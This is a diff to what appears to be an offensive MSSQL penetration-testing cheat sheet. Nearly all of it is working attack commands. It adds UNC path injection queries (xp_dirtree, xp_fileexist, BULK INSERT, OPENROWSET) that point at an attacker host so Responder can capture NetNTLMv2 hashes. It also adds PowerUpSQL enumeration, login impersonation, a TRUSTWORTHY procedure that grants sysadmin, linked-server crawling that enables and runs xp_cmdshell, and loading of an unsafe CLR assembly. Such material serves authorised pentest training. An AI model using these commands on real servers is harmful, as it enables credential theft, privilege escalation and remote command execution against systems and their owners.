@@ -102,17 +102,20 @@ enable_xp_cmdshell
 xp_cmdshell whoami
 ```
 
-### UNC Path Injection (`xp_dirtree`)
+### UNC Path Injection (`xp_dirtree` / `BULK INSERT` / `OPENROWSET`)
 
 Capture NetNTLMv2 hash with Responder:
 
 ```bash
-sudo responder -I tun0
+sudo responder -I <INTERFACE>
 ```
 
 ```sql
 xp_dirtree //<ATTACKER_IP>/doesnotexists
-exec master.sys.xp_dirtree '\\<ATTACKER_IP>\doesnotexists',1,1
+EXEC master.sys.xp_dirtree '\\<ATTACKER_IP>\share', 1, 1;
+EXEC xp_fileexist '\\<ATTACKER_IP>\share\file.txt';
+BULK INSERT tempdb..test FROM '\\<ATTACKER_IP>\share\file.txt';
+SELECT * FROM OPENROWSET(BULK '\\<ATTACKER_IP>\share\test.txt', SINGLE_CLOB) AS tmp;
 ```
 
 ### File Existence Check
@@ -120,4 +123,88 @@ exec master.sys.xp_dirtree '\\<ATTACKER_IP>\doesnotexists',1,1
 ```sql
 xp_fileexist 'C:\'
 SELECT * FROM sys.dm_os_file_exists ('adsnt.dll')
+```
+
+---
+
+## AD & Privilege Escalation Paths
+
+### Enumeration Queries & `PowerUpSQL`
+
+```sql
+SELECT SYSTEM_USER, USER_NAME(), IS_SRVROLEMEMBER('sysadmin');
+SELECT name, type_desc, is_disabled FROM sys.server_principals;
+SELECT name, is_trustworthy_on, suser_sname(owner_sid) AS owner FROM sys.databases;
+SELECT * FROM fn_my_permissions(NULL, 'SERVER');
+```
+
+```powershell
+Import-Module .\PowerUpSQL.ps1
+Get-SQLInstanceDomain -Verbose
+Get-SQLInstanceBroadcast -Verbose
+Get-SQLInstanceScanUDP -Verbose
+Get-SQLInstanceDomain | Get-SQLConnectionTestThreaded -Verbose
+Get-SQLServerInfo -Instance '<TARGET_HOST>\<INSTANCE>'
+```
+
+### Login Impersonation (`EXECUTE AS`)
+
+```sql
+SELECT DISTINCT b.name FROM sys.server_permissions a
+INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id
+WHERE a.permission_name = 'IMPERSONATE';
+
+EXECUTE AS LOGIN = 'sa';
+SELECT IS_SRVROLEMEMBER('sysadmin');
+REVERT;
+```
+
+```powershell
+Invoke-SQLAuditPrivImpersonateLogin -Instance '<INSTANCE>' -Verbose
+Invoke-SQLEscalatePriv -Instance '<INSTANCE>' -Verbose
+```
+
+### `TRUSTWORTHY` Database Abuse
+
+```sql
+USE <TRUSTWORTHY_DB>;
+CREATE PROCEDURE sp_escalate WITH EXECUTE AS OWNER AS
+BEGIN
+  EXEC sp_addsrvrolemember '<DOMAIN>\<USERNAME>', 'sysadmin';
+END;
+EXEC sp_escalate;
+```
+
+### Linked Server Attacks & Double-Hop Crawling
+
+```sql
+EXEC sp_linkedservers;
+EXEC sp_helplinkedsrvlogin;
+SELECT * FROM OPENQUERY([<LINKED_SERVER>], 'SELECT SYSTEM_USER, IS_SRVROLEMEMBER(''sysadmin'')');
+EXEC ('EXEC sp_configure ''show advanced options'', 1; RECONFIGURE; EXEC sp_configure ''xp_cmdshell'', 1; RECONFIGURE;') AT [<LINKED_SERVER>];
+EXEC ('EXEC xp_cmdshell ''whoami''') AT [<LINKED_SERVER>];
+
+-- Double hop (A -> B -> C)
+SELECT * FROM OPENQUERY([<SERVER_B>], 'SELECT * FROM OPENQUERY([<SERVER_C>], ''SELECT SYSTEM_USER'')');
+EXEC ('EXEC (''EXEC xp_cmdshell ''''whoami'''''') AT [<SERVER_C>]') AT [<SERVER_B>];
+```
+
+```powershell
+Get-SQLServerLinkCrawl -Instance '<INSTANCE>' -Verbose
+Get-SQLServerLinkCrawl -Instance '<INSTANCE>' -Query 'EXEC xp_cmdshell ''whoami'''
+```
+
+### CLR Assembly Execution (`sysadmin`)
+
+```sql
+EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+EXEC sp_configure 'clr enabled', 1; RECONFIGURE;
+EXEC sp_configure 'clr strict security', 0; RECONFIGURE;
+CREATE ASSEMBLY evil FROM 0x4D5A... WITH PERMISSION_SET = UNSAFE;
+CREATE PROCEDURE [dbo].[cmd_exec] @execCommand NVARCHAR(4000) AS EXTERNAL NAME [evil].[StoredProcedures].[cmd_exec];
+EXEC cmd_exec 'whoami';
+```
+
+```powershell
+Invoke-SQLOSCmdCLR -Instance '<INSTANCE>' -Command 'whoami' -Verbose
 ```
